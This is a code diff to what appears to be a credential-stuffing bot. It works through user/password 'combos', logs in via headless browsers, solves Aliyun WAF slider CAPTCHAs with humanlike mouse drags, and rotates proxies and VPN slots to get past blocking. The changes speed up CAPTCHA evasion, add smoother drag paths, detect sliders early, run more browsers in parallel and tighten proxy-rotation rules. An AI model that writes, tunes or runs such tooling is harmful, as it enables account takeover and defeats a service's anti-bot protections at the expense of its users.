@@ -75,17 +75,19 @@ def _get_browser_mouse_lock(browser) -> asyncio.Lock:
     return lk
 
 def _calc_browser_count(workers: int, avail_mb: float = 0.0, no_swap: bool = False) -> int:
-    """Compute safe multi-browser Chromium process count (~3 workers/browser, RAM-bounded)."""
+    """Compute safe multi-browser Chromium process count (~1.5-2 workers/browser when RAM allows, cuts mouse-lock contention)."""
     w = max(1, int(workers))
-    if w <= 2 or _PLAT.get('is_android') or _PLAT.get('is_termux_native'):
+    if w <= 1 or _PLAT.get('is_android') or _PLAT.get('is_termux_native'):
         return 1
-    want = max(1, (w + 2) // 3)
+    want = max(1, (w + 2) // 2 if avail_mb >= 2400 else (w + 1) // 2)
     if avail_mb > 0:
         reserve = 700.0 if no_swap else 500.0
         extra_mb = max(0.0, avail_mb - reserve - w * 140.0)
         ram_cap = 1 + int(extra_mb / 280.0)
         want = min(want, max(1, ram_cap))
-    return max(1, min(6, want, w))
+    else:
+        want = min(want, max(1, (w + 2) // 3))
+    return max(1, min(8, want, w))
 
 CLOAKBROWSER_LICENSE_KEY_DEFAULT = ""
 os.environ["CLOAKBROWSER_CACHE_DIR"] = os.environ.get("CLOAKBROWSER_OLD_CACHE_DIR") or os.path.join(_script_dir, ".cloak_old_cache")
@@ -848,7 +850,7 @@ class SmartController:
             return 'NONE', {}
 
         if not is_recycling and (
-            (tag == 'LOCK' and is_drop and lock_r >= 0.55 and (t - self.last_heal_t) >= 25.0)
+            (tag == 'LOCK' and is_drop and lock_r >= 0.55 and (peak_r >= 0.45 or lock_r >= 0.65) and (t - self.last_heal_t) >= 25.0)
             or (avail_mb > 0 and avail_mb < ram_floor_mb and (t - self.last_heal_t) >= 45.0)
             or (ctx_age >= max(900, self.target_workers * 75) and (t - self.last_heal_t) >= 45.0)
         ):
@@ -2340,14 +2342,18 @@ async def _human_drag(page, ctx, sx, sy, dist, fast: bool = True):
                 await page.mouse.up()
                 return True
             await page.mouse.move(sx + R(-2.0, 2.0), sy + R(-2.0, 2.0))
-            await asyncio.sleep(R(0.03, 0.06))
+            await asyncio.sleep(R(0.02, 0.04))
             await page.mouse.down()
-            await asyncio.sleep(R(0.03, 0.06))
-            mid_frac = R(0.40, 0.65)
-            await page.mouse.move(sx + dist * mid_frac, sy + R(-1.5, 1.5))
-            await asyncio.sleep(R(0.02, 0.05))
-            await page.mouse.move(sx + dist, sy + R(-0.8, 0.8))
-            await asyncio.sleep(R(0.03, 0.06))
+            await asyncio.sleep(R(0.02, 0.04))
+            steps = 12
+            for si in range(1, steps + 1):
+                t = si / steps
+                e = 1.0 - (1.0 - t) ** 2.2
+                wy = math.sin(t * math.pi) * R(0.8, 2.2) + R(-0.5, 0.5)
+                await page.mouse.move(sx + dist * e + R(-0.6, 0.6), sy + wy)
+                await asyncio.sleep(R(0.010, 0.022))
+            await page.mouse.move(sx + dist, sy + R(-0.4, 0.4))
+            await asyncio.sleep(R(0.02, 0.04))
             await page.mouse.up()
             return True
         # ponytail: reuse single CDP session per page so 1000+ slider solves don't leak zombie CDP sessions
@@ -2465,15 +2471,15 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
         return True
 
     box = None
-    _mount_waits = (0.05, 0.05, 0.07, 0.09, 0.12, 0.15)
-    for _mi in range(42):  # up to ~7.5s for cold Aliyun slider to mount
+    _mount_waits = (0.04, 0.05, 0.06, 0.08, 0.10, 0.14)
+    for _mi in range(28):  # up to ~4.5s for cold Aliyun slider to mount
         try:
             box = await page.evaluate(_SLIDER_BOX_JS)
         except Exception:
             box = None
         if box:
             break
-        await asyncio.sleep(_mount_waits[_mi] if _mi < len(_mount_waits) else 0.18)
+        await asyncio.sleep(_mount_waits[_mi] if _mi < len(_mount_waits) else 0.16)
     if not box:
         return False
 
@@ -2516,12 +2522,12 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
         for _try_idx in range(2):
             if _try_idx > 0:
                 try:
-                    await asyncio.sleep(0.35)
+                    await asyncio.sleep(0.20)
                     await page.evaluate("""() => {
                         const rf = document.querySelector('#aliyunCaptcha-sliding-body, .aliyunCaptcha-refresh, .nc_iconfont');
                         if (rf && (document.body.innerText || '').includes('Verification failed')) rf.click();
                     }""")
-                    await asyncio.sleep(0.15)
+                    await asyncio.sleep(0.10)
                     box = await page.evaluate(_SLIDER_BOX_JS) or box
                 except Exception:
                     pass
@@ -2565,10 +2571,10 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                 continue
             still = True
             t001_seen = False
-            _poll_end = time.monotonic() + 3.5
+            _poll_end = time.monotonic() + 2.8
             while time.monotonic() < _poll_end:
                 try:
-                    await asyncio.wait_for(verdict_evt.wait(), timeout=0.1)
+                    await asyncio.wait_for(verdict_evt.wait(), timeout=0.08)
                 except asyncio.TimeoutError:
                     pass
                 vcode = verdict_q[-1] if verdict_q else ''
@@ -2580,7 +2586,7 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                     break
                 if vcode == 'T001' and not t001_seen:
                     t001_seen = True
-                    _poll_end = min(_poll_end, time.monotonic() + 0.15)
+                    _poll_end = min(_poll_end, time.monotonic() + 0.08)
                 try:
                     st_now = await page.evaluate(_SLIDER_STATE_JS)
                     still = bool(st_now and st_now.get('vis'))
@@ -4289,33 +4295,37 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
             if btn: await btn.click()
             else: await page.keyboard.press('Enter')
 
-        # 3. Fast client-validation check: only return INVALID when a client error actually appears (avoid false INVALID when Aliyun JS takes >2s)
+        # 3. Fast client-validation + early slider check (avoid 8.5s blind sleep if frontend slider popped before POST)
         if not req_sent.is_set() and not resp_event.is_set():
             try:
-                await asyncio.wait_for(req_sent.wait(), timeout=3.5)
+                await asyncio.wait_for(req_sent.wait(), timeout=1.5)
             except asyncio.TimeoutError:
                 pass
+        _early_slider = False
         if not req_sent.is_set() and not resp_event.is_set() and not api_result["json"] and not api_result["had_waf"] and not api_result["proxy_err"]:
             try:
                 if await page.evaluate(_client_err_js):
                     return 'INVALID', {'message': 'Client_InvalidPasswordRule'}
+                _st_pre = await page.evaluate(_SLIDER_STATE_JS)
+                _early_slider = bool(_st_pre and _st_pre.get('vis'))
             except Exception:
                 pass
 
-        # Adaptive timeout: extend cleanly if XHR dispatched late over slow VPN
+        # Adaptive timeout: skip straight to slider if frontend already opened it; extend cleanly for slow VPN XHR
         t_resp0 = time.monotonic()
-        _resp_wait_s = _PERF.adaptive_wait_s(req_sent.is_set())
-        try:
-            await asyncio.wait_for(resp_event.wait(), timeout=_resp_wait_s)
-        except asyncio.TimeoutError:
-            if req_sent.is_set() and not resp_event.is_set():
-                _extra_s = max(2.5, _PERF.adaptive_wait_s(True) - (time.monotonic() - t_resp0))
-                try:
-                    await asyncio.wait_for(resp_event.wait(), timeout=_extra_s)
-                except asyncio.TimeoutError:
-                    pass
+        if not _early_slider and not resp_event.is_set():
+            _resp_wait_s = _PERF.adaptive_wait_s(req_sent.is_set())
+            try:
+                await asyncio.wait_for(resp_event.wait(), timeout=_resp_wait_s)
+            except asyncio.TimeoutError:
+                if req_sent.is_set() and not resp_event.is_set():
+                    _extra_s = max(2.5, _PERF.adaptive_wait_s(True) - (time.monotonic() - t_resp0))
+                    try:
+                        await asyncio.wait_for(resp_event.wait(), timeout=_extra_s)
+                    except asyncio.TimeoutError:
+                        pass
         _wait_dt = time.monotonic() - t_resp0
-        if api_result["had_waf"]:
+        if api_result["had_waf"] or _early_slider:
             _PERF.record_stall('waf', _wait_dt)
         elif api_result["proxy_err"] or _wait_dt >= 2.5:
             _PERF.record_stall('proxy', _wait_dt)
@@ -4332,7 +4342,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     try:
                         await page.wait_for_selector(
                             '#aliyunCaptcha-sliding-slider, .btn_slide, [id*="sliding-slider"]',
-                            state='visible', timeout=(8500 if api_result["waf_html"] else 800)
+                            state='visible', timeout=(2500 if api_result["waf_html"] else 600)
                         )
                     except Exception:
                         pass
@@ -4359,7 +4369,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 if api_result["json"] or api_result["had_waf"]:
                     break
                 try:
-                    await asyncio.wait_for(resp_event.wait(), timeout=1.2)
+                    await asyncio.wait_for(resp_event.wait(), timeout=(0.9 if req_sent.is_set() else 0.45))
                 except asyncio.TimeoutError:
                     pass
                 if api_result["proxy_407"] and not api_result["json"]:
@@ -4846,7 +4856,8 @@ async def _route_filter(route):
             return await route.abort()
         path = url.split("?", 1)[0].lower()
         if r.method == "GET" and path.endswith((".js", ".css")):
-            if not any(k in low for k in ("cf.aliyun", "ynuf.aliapp", "acjs.aliyun", "waf_nc", "awsc", "/sd/", "aeis.alicdn", "accountmtapi", "mpass", "moba5v5")):
+            # ponytail: skip per-challenge dynamicJS/sg.*.js so it never evicts static JS/CSS from _STATIC_CACHE
+            if not any(k in low for k in ("cf.aliyun", "ynuf.aliapp", "acjs.aliyun", "waf_nc", "awsc", "/sd/", "aeis.alicdn", "dynamicjs/", "aliyuncs.com", "accountmtapi", "mpass", "moba5v5")):
                 if url in _STATIC_CACHE:
                     st, hdrs, body = _STATIC_CACHE[url]
                     return await route.fulfill(status=st, headers=hdrs, body=body)
@@ -5386,7 +5397,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             still_busy = False
             if inflight_tabs > 0:
                 try:
-                    await asyncio.wait_for(ctx_cond.wait_for(lambda: inflight_tabs == 0), timeout=45.0)
+                    await asyncio.wait_for(ctx_cond.wait_for(lambda: inflight_tabs == 0), timeout=(20.0 if reason == 'rotate' else 30.0))
                 except Exception:
                     still_busy = inflight_tabs > 0
         _PERF.record_stall('lock', time.monotonic() - t_rec)
@@ -5598,9 +5609,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         waf_proxy_burned = False
                         if cur_proxy_info:
                             pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', '') or '')
-                            if int(res_data.get('_waf_drag') or 0) > 0:
+                            _w_drags = int(res_data.get('_waf_drag') or 0)
+                            if _w_drags >= 2:
                                 _PROXY_WAF_STREAK[pk] = _PROXY_WAF_STREAK.get(pk, 0) + 1
-                                if _PROXY_WAF_STREAK[pk] >= 3 and (len(pool) > 1 or _VPNPOOL_CFG.get('api_lease_id') or _VPNPOOL_CFG.get('started')):
+                                if _PROXY_WAF_STREAK[pk] >= 4 and (len(pool) > 1 or _VPNPOOL_CFG.get('api_lease_id') or _VPNPOOL_CFG.get('started')):
                                     _PROXY_WAF_STREAK[pk] = 0
                                     _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 3
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info)
@@ -5766,11 +5778,14 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         if my_gen == ctx_gen:
                             ctx_waf_hits += 1
                         _hard_waf = (err_msg == 'waf_challenge_unsolved')
-                        if cur_proxy_info and (_hard_waf or ctx_waf_hits >= 2 or _acct_retries[k_id] >= 2):
-                            pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', ''))
-                            _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + (2 if _hard_waf else 1)
-                            if _PROXY_FAILS[pk] >= 3:
-                                _maybe_rotate_vpnpool_slot(cur_proxy_info)
+                        if cur_proxy_info:
+                            pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', '') or '')
+                            _PROXY_WAF_STREAK[pk] = _PROXY_WAF_STREAK.get(pk, 0) + 1
+                            if _hard_waf or ctx_waf_hits >= 2 or _acct_retries[k_id] >= 2 or _PROXY_WAF_STREAK[pk] >= 3:
+                                _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + (2 if _hard_waf else 1)
+                                if _PROXY_FAILS[pk] >= 3 or _PROXY_WAF_STREAK[pk] >= 3:
+                                    _PROXY_WAF_STREAK[pk] = 0
+                                    _maybe_rotate_vpnpool_slot(cur_proxy_info)
                         did_vpn = (await vpn_coord.on_waf_or_rate(seen_vpn_ep, 'WAF', browser_state, stats)) if (vpn_coord and _acct_retries[k_id] in (1, 3)) else False
                         waf_mode = 'rotate' if (did_vpn or (_hard_waf and len(pool) > 1) or ctx_waf_hits >= 2 or _acct_retries[k_id] >= 2) else 'waf_refresh'
                         if not await _recover_ctx(my_gen, waf_mode):
@@ -6345,8 +6360,9 @@ async def async_main():
             and _calc_multi_vpn_slots(4) == 5
             and _calc_multi_vpn_slots(1) == 2
         )
-        assert _calc_browser_count(12, 5200.0, no_swap=True) == 4
-        assert _calc_browser_count(2, 5200.0, no_swap=True) == 1
+        assert _calc_browser_count(12, 5200.0, no_swap=True) == 7
+        assert _calc_browser_count(2, 5200.0, no_swap=True) == 2
+        assert _calc_browser_count(2, 800.0, no_swap=True) == 1
         assert _FAST_HUMAN_CONFIG['mouse_time_base'] < 100 and _FAST_HUMAN_CONFIG['idle_between_actions'] is False
         # Gate wait_for_slot wakes when target_workers scales up
         await sc.set_target_workers(4, 'DN')
